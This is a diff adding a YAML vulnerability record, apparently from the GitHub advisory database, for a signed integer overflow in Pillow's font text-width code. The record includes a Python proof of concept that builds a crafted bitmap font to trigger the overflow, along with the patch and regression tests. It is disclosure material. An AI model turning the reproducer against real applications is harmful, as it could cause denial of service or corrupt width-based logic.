@@ -1,0 +1,279 @@
+advisory_id: GHSA-4rm8-3hmm-39fg
+datasource_id: github_osv/GHSA-4rm8-3hmm-39fg
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-4rm8-3hmm-39fg/GHSA-4rm8-3hmm-39fg.json
+aliases:
+  - CVE-2026-96641
+summary: |
+  Pillow: Reachable undefined behavior in native integer operations, potentially leading to denial of service or logic integrity compromise
+  ### Summary
+  Affected Object and Source
+
+  Package: Pillow 12.3.0
+  Source: PyPI sdist pillow-12.3.0.tar.gz
+  SHA-256: 3b8182a766685eaa002637e28b4ec8d6b18819a0c71f579bf0dbaa5830297cce
+  Sink: src/_imaging.c:2809:15, xsize += dx
+
+  ### Details
+  The code in Pillow 12.3.0 is:
+  ```c
+  for (xsize = 0; *text; text++) {
+      int dx = self->glyphs[*text].dx;
+      if (dx > 0 && xsize > INT_MAX - dx) {
+          PyErr_SetString(PyExc_OverflowError, "Width too large");
+          return -1;
+      }
+      xsize += dx;
+  }
+  ```
+  The PILfont glyph advance is parsed from a signed 16-bit field, so the valid range for `dx` is `[-32768, 32767]`. The existing check only proves:
+  `dx > 0 => xsize <= INT_MAX - dx`
+  It does **not** prove the other half of the contract:
+  `dx < 0 => xsize >= INT_MIN - dx`
+  Taking `dx = -32768` and repeating it 65,537 times, the mathematical sum is `-2,147,516,416`, which is less than `INT_MIN = -2,147,483,648`. On the 65,537th addition, the operation `-2147483648 + -32768` is performed, resulting in **C signed overflow undefined behavior**.
+
+  ### PoC
+  ```python
+  """Minimal public-API reproducer for the Pillow 12.3.0 textwidth underflow.
+
+  Run with an ordinary Pillow 12.3.0 build to observe the wrapped width, or with
+  the PyC-Contract UBSan build to obtain the exact native diagnostic.
+  """
+
+  from __future__ import annotations
+
+  import struct
+  from io import BytesIO
+
+  import PIL
+  from PIL import Image, ImageFont
+
+
+  ADVANCE = -(2**15)
+  CONTROL_REPEAT = 65_536
+  WITNESS_REPEAT = 65_537
+
+
+  def bitmap_font(advance: int) -> ImageFont.ImageFont:
+      metrics = bytearray(256 * 20)
+      glyph_offset = ord("A") * 20
+      metrics[glyph_offset : glyph_offset + 2] = struct.pack(">h", advance)
+      font_data = b"PILfont\n;;;;;;1;\nDATA\n" + bytes(metrics)
+      font = ImageFont.ImageFont()
+      font._load_pilfont_data(BytesIO(font_data), Image.new("1", (1, 1)))
+      return font
+
+
+  def main() -> None:
+      font = bitmap_font(ADVANCE)
+      print(f"Pillow={PIL.__version__}")
+      print(f"control_math={ADVANCE * CONTROL_REPEAT}")
+      print(f"control_return={font.getlength('A' * CONTROL_REPEAT)}")
+      print(f"witness_math={ADVANCE * WITNESS_REPEAT}")
+      print(f"witness_return={font.getlength('A' * WITNESS_REPEAT)}")
+
+
+  if __name__ == "__main__":
+      main()
+  ```
+
+  Observations from a regular 12.3.0 release build:
+
+  ```text
+  Pillow=12.3.0
+  control_math=-2147483648
+  control_return=0
+  witness_math=-2147516416
+  witness_return=2147450880
+  ```
+
+  The adjacent control uses 65,536 repetitions, producing a mathematical result of exactly `INT_MIN`, and the function subsequently returns 0 according to existing semantics. Adding just a single character flips the return value to `2,147,450,880`.
+
+
+  ### Impact
+  The directly confirmed impact is width semantic integrity violation: getlength() and boundary calculations based on getsize() may return a huge positive value, while the true mathematical width is negative. The high-level getmask() typically passes through the decompression-bomb check, which mitigates the risk of direct massive allocation; however, internal font objects and applications that use the width for layout, quotas, serialization, or subsequent allocations may be affected by resource consumption or logic errors.
+
+  Therefore, the current recommended severity rating is "Reachable native integer undefined behavior, with potential DoS/logic integrity impact; specific security severity to be confirmed by the upstream threat model", rather than a memory corruption vulnerability.
+
+  ### Recommended Patch and Regression Tests
+
+  It is recommended to extend the overflow check to cover both directions:
+  ```c
+  if ((dx > 0 && xsize > INT_MAX - dx) ||
+      (dx < 0 && xsize < INT_MIN - dx)) {
+      PyErr_SetString(PyExc_OverflowError, "Width too large");
+      return -1;
+  }
+  ```
+  At a minimum, four test cases should be added:
+  1. `dx = 32767, repeat = 65538` — upper adjacent control (should succeed);
+  2. `dx = 32767, repeat = 65539` — should raise `OverflowError`;
+  3. `dx = -32768, repeat = 65536` — lower adjacent control (should succeed);
+  4. `dx = -32768, repeat = 65537` — should raise `OverflowError`.
+
+  Additionally, it should be verified that exception propagation is consistent across `getlength()`, `getbbox()`, `getmask()`, and the underlying `font.getsize()`.
+impacted_packages:
+  - purl: pkg:pypi/pillow
+    affected_versions: vers:pypi/<13.0.0
+    fixed_versions: vers:pypi/13.0.0
+    affected_packages:
+      - pkg:pypi/pillow@1.0
+      - pkg:pypi/pillow@1.1
+      - pkg:pypi/pillow@1.2
+      - pkg:pypi/pillow@1.3
+      - pkg:pypi/pillow@1.4
+      - pkg:pypi/pillow@1.5
+      - pkg:pypi/pillow@1.6
+      - pkg:pypi/pillow@1.7.0
+      - pkg:pypi/pillow@1.7.1
+      - pkg:pypi/pillow@1.7.2
+      - pkg:pypi/pillow@1.7.3
+      - pkg:pypi/pillow@1.7.4
+      - pkg:pypi/pillow@1.7.5
+      - pkg:pypi/pillow@1.7.6
+      - pkg:pypi/pillow@1.7.7
+      - pkg:pypi/pillow@1.7.8
+      - pkg:pypi/pillow@2.0.0
+      - pkg:pypi/pillow@2.1.0
+      - pkg:pypi/pillow@2.2.0
+      - pkg:pypi/pillow@2.2.1
+      - pkg:pypi/pillow@2.2.2
+      - pkg:pypi/pillow@2.3.0
+      - pkg:pypi/pillow@2.3.1
+      - pkg:pypi/pillow@2.3.2
+      - pkg:pypi/pillow@2.4.0
+      - pkg:pypi/pillow@2.5.0
+      - pkg:pypi/pillow@2.5.1
+      - pkg:pypi/pillow@2.5.2
+      - pkg:pypi/pillow@2.5.3
+      - pkg:pypi/pillow@2.6.0
+      - pkg:pypi/pillow@2.6.1
+      - pkg:pypi/pillow@2.6.2
+      - pkg:pypi/pillow@2.7.0
+      - pkg:pypi/pillow@2.8.0
+      - pkg:pypi/pillow@2.8.1
+      - pkg:pypi/pillow@2.8.2
+      - pkg:pypi/pillow@2.9.0
+      - pkg:pypi/pillow@3.0.0
+      - pkg:pypi/pillow@3.1.0rc1
+      - pkg:pypi/pillow@3.1.0
+      - pkg:pypi/pillow@3.1.1
+      - pkg:pypi/pillow@3.1.2
+      - pkg:pypi/pillow@3.2.0
+      - pkg:pypi/pillow@3.3.0
+      - pkg:pypi/pillow@3.3.1
+      - pkg:pypi/pillow@3.3.2
+      - pkg:pypi/pillow@3.3.3
+      - pkg:pypi/pillow@3.4.0
+      - pkg:pypi/pillow@3.4.1
+      - pkg:pypi/pillow@3.4.2
+      - pkg:pypi/pillow@4.0.0
+      - pkg:pypi/pillow@4.1.0
+      - pkg:pypi/pillow@4.1.1
+      - pkg:pypi/pillow@4.2.0
+      - pkg:pypi/pillow@4.2.1
+      - pkg:pypi/pillow@4.3.0
+      - pkg:pypi/pillow@5.0.0
+      - pkg:pypi/pillow@5.1.0
+      - pkg:pypi/pillow@5.2.0
+      - pkg:pypi/pillow@5.3.0
+      - pkg:pypi/pillow@5.4.0.dev0
+      - pkg:pypi/pillow@5.4.0
+      - pkg:pypi/pillow@5.4.1
+      - pkg:pypi/pillow@6.0.0
+      - pkg:pypi/pillow@6.1.0
+      - pkg:pypi/pillow@6.2.0
+      - pkg:pypi/pillow@6.2.1
+      - pkg:pypi/pillow@6.2.2
+      - pkg:pypi/pillow@7.0.0
+      - pkg:pypi/pillow@7.1.0
+      - pkg:pypi/pillow@7.1.1
+      - pkg:pypi/pillow@7.1.2
+      - pkg:pypi/pillow@7.2.0
+      - pkg:pypi/pillow@8.0.0
+      - pkg:pypi/pillow@8.0.1
+      - pkg:pypi/pillow@8.1.0
+      - pkg:pypi/pillow@8.1.1
+      - pkg:pypi/pillow@8.1.2
+      - pkg:pypi/pillow@8.2.0
+      - pkg:pypi/pillow@8.3.0
+      - pkg:pypi/pillow@8.3.1
+      - pkg:pypi/pillow@8.3.2
+      - pkg:pypi/pillow@8.4.0
+      - pkg:pypi/pillow@9.0.0
+      - pkg:pypi/pillow@9.0.1
+      - pkg:pypi/pillow@9.1.0
+      - pkg:pypi/pillow@9.1.1
+      - pkg:pypi/pillow@9.2.0
+      - pkg:pypi/pillow@9.3.0
+      - pkg:pypi/pillow@9.4.0
+      - pkg:pypi/pillow@9.5.0
+      - pkg:pypi/pillow@10.0.0
+      - pkg:pypi/pillow@10.0.1
+      - pkg:pypi/pillow@10.1.0
+      - pkg:pypi/pillow@10.2.0
+      - pkg:pypi/pillow@10.3.0
+      - pkg:pypi/pillow@10.4.0
+      - pkg:pypi/pillow@11.0.0
+      - pkg:pypi/pillow@11.1.0
+      - pkg:pypi/pillow@11.2.1
+      - pkg:pypi/pillow@11.3.0
+      - pkg:pypi/pillow@12.0.0
+      - pkg:pypi/pillow@12.1.0
+      - pkg:pypi/pillow@12.1.1
+      - pkg:pypi/pillow@12.2.0
+      - pkg:pypi/pillow@12.3.0
+    fixed_packages:
+      - pkg:pypi/pillow@13.0.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/python-pillow/pillow
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/python-pillow/pillow
+        commit: 80de4be9e38d3a6148dd4d8491eb80cd12b760a4
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '6.5'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:N/I:N/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-4rm8-3hmm-39fg/GHSA-4rm8-3hmm-39fg.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-190
+references:
+  - url: https://github.com/python-pillow/Pillow
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/commit/80de4be9e38d3a6148dd4d8491eb80cd12b760a4
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/pull/10010
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/releases/tag/13.0.0
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/security/advisories/GHSA-4rm8-3hmm-39fg
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-96641
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-22 16:01:14+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '5.9'
+  risk_score: '3.0'
